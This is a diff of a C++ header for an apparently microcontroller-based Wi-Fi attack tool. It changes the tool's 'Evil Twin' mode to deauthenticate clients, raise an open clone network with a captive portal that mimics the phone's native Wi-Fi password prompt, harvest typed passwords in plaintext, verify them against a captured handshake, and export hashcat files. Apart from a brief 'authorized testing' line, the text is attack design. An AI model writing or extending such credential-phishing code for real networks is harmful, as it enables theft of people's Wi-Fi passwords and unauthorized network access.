@@ -1,8 +1,10 @@
-// Evil Twin mode: one-button coordinated attack with cryptographic proof.
-// Phases: CAPTURE (deauth + grab the real handshake) -> TWIN (WPA2 clone with
-// the SAME SSID so the victim's OS shows its native password prompt; each
-// victim's 4-way handshake is captured as proof) -> FINISH. The operator joins
-// the clone with ET_CLONE_PSK to reach /panel. For authorized testing only.
+// Evil Twin mode: one-button coordinated attack.
+// Phases: CAPTURE (deauth + sniff the REAL AP's 4-way handshake) -> TWIN (raise
+// an OPEN clone with the same SSID + captive portal; the victim's phone auto-
+// opens a native-looking "enter Wi-Fi password" sheet and the typed password is
+// captured in PLAINTEXT) -> FINISH. The captured real-AP handshake is the oracle
+// that proves a typed/guessed password is the network's real one. The operator
+// reaches /panel by joining the open clone. For authorized testing only.
 #pragma once
 #include <Arduino.h>
 #include "wpa_verify.h"
@@ -16,18 +18,27 @@ void    etStop();
 void    etTick();                 // phase/radio state machine (hardware)
 EtPhase etPhase();
 
-// Record one captured victim handshake as an evidence row (deduplicated by
-// the victim's MAC). Called by etTick when a handshake completes.
+// Record a password the victim typed into the captive portal, in PLAINTEXT
+// (deduplicated by the victim's MAC). If the real-AP handshake has been
+// captured, the password is immediately verified against it (correct/wrong),
+// otherwise it is stored as captured-but-unverified.
+void    etHarvest(const String& mac, const String& pass);
+
+// Store the REAL target AP's captured 4-way handshake as the verification
+// oracle; re-checks any already-harvested passwords against it. Called by
+// etTick when a handshake completes.
 void    etOnHandshake(const Handshake& hs);
 
-// Verify a candidate password against every captured handshake, updating each
-// row's result to correct/wrong. Returns how many rows now verify as correct.
+// Verify an operator-supplied candidate against the captured handshake oracle,
+// marking any harvested row whose password matches. Returns how many rows are
+// now correct. VERIFY works only once a handshake has been captured.
 int     etVerify(const String& candidate);
+bool    etHasHandshake();         // true once the real-AP handshake oracle exists
 
 String  etStatusJson();
 String  etEvidenceJson();
-size_t  etEvidenceCsv(char* out, size_t cap);  // CSV-escaped
-size_t  etEvidenceHc22000(uint8_t* out, size_t cap);  // hashcat 22000, all handshakes
+size_t  etEvidenceCsv(char* out, size_t cap);         // CSV-escaped
+size_t  etEvidenceHc22000(uint8_t* out, size_t cap);  // hashcat 22000 (the oracle)
 void    etEvidenceClear();
 
 #ifdef PIO_UNIT_TESTING
